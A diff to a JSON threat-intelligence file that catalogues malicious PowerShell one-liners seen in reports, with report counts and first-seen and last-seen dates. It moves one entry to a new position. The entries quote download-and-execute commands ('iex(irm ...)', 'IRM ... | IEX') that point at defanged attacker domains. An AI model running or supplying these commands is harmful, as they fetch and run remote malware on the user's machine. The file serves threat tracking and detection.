@@ -446,23 +446,6 @@
     ]
   },
   {
-    "Pattern": "try{iwr <URL> >$null}catch{};iex(irm <URL>);exit",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 5,
-    "FirstSeen": "2026-12-01T04:45:50.841000+00:00",
-    "LastSeen": "2026-12-01T21:16:31.831000+00:00",
-    "ReportIds": [
-      "cmx47rwh60fwf0omlg44t9sys",
-      "cmx486gkd0fxd0oml2d01pl17",
-      "cmx486ojb0fye0oml4k50v0w2",
-      "cmx4smydw00yt0omlfwugifr2",
-      "cmx575xg605ir0omlozk141or"
-    ],
-    "PayloadExamples": [
-      "try{iwr https://hotelcapodistella-elba[.]com/KpV >$null}catch{};iex(irm ocaoaooaevcian[.]com/h);exit"
-    ]
-  },
-  {
     "Pattern": "IRM <URL>\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX",
     "DistinctPayloadCount": 1,
     "ReportCount": 3,
@@ -475,6 +458,20 @@
     ],
     "PayloadExamples": [
       "IRM fastly[.]jsdelivr[.]net/g\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX"
+    ]
+  },
+  {
+    "Pattern": "try{iwr <URL> >$null}catch{};iex(irm <URL>);exit",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 2,
+    "FirstSeen": "2026-12-01T14:29:51.895000+00:00",
+    "LastSeen": "2026-12-01T21:16:31.831000+00:00",
+    "ReportIds": [
+      "cmx4smydw00yt0omlfwugifr2",
+      "cmx575xg605ir0omlozk141or"
+    ],
+    "PayloadExamples": [
+      "try{iwr https://hotelcapodistella-elba[.]com/KpV >$null}catch{};iex(irm ocaoaooaevcian[.]com/h);exit"
     ]
   },
   {
